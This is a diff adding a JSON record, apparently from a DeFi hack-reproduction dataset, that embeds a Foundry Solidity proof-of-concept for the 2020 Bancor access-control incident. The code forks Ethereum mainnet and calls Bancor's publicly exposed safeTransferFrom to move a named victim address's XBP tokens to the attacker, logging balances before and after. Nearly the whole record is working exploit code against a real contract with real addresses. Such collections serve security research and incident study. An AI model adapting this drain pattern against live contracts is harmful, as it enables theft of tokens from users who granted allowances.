@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20200601_bancor",
+  "slug": "bancor_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Bancor",
+  "attack_date": "2020-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Bancor - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\nBancor Protocol Access Control Exploit PoC\n\nSome of the newly deployed Bancor contracts had the 'safeTransferFrom' function public.\n\nAs a result, if any user had granted approval to these contracts was vulnerable.\n\nThe attacker can check if an user had granted an allowance to Bancor Contracts to transfer the ERC20 token \n\nExample tx - https://etherscan.io/tx/0x4643b63dcbfc385b8ab8c86cbc46da18c2e43d277de3e5bc3b4516d3c0fdeb9f\n*/\n\ninterface IBancor {\n    function safeTransferFrom(IERC20 _token, address _from, address _to, uint256 _value) external;\n}\n\ncontract BancorExploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    address bancorAddress = 0x5f58058C0eC971492166763c8C22632B583F667f;\n    address victim = 0xfd0B4DAa7bA535741E6B5Ba28Cba24F9a816E67E;\n    address attacker = address(this);\n    IERC20 XBPToken = IERC20(0x28dee01D53FED0Edf5f6E310BF8Ef9311513Ae40);\n\n    IBancor bancorContract = IBancor(bancorAddress);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 10_307_563); // fork mainnet at 10307563\n    }\n\n    function testsafeTransfer() public {\n        emit log_named_uint(\n            \"Victim XBPToken Allowance to Bancor Contract : \", (XBPToken.allowance(victim, bancorAddress) / 1 ether)\n        );\n        emit log_named_uint(\"[Before Attack]Victim XBPToken Balance : \", (XBPToken.balanceOf(victim)) / 1 ether);\n        emit log_named_uint(\"[Before Attack]Attacker XBPToken Balance : \", (XBPToken.balanceOf(attacker)) / 1 ether);\n\n        cheats.prank(address(this));\n        bancorContract.safeTransferFrom(\n            IERC20(address(XBPToken)),\n            victim,\n            attacker,\n            XBPToken.balanceOf(victim) //905987977635678910008152\n        );\n        emit log_string(\"--------------------------------------------------------------\");\n        emit log_named_uint(\"[After Attack]Victim XBPToken Balance : \", (XBPToken.balanceOf(victim)) / 1 ether);\n        emit log_named_uint(\"[After Attack]Attacker XBPToken Balance : \", (XBPToken.balanceOf(attacker)) / 1 ether);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2020-06/Bancor_exp.sol",
+    "is_unlisted": true
+  }
+}
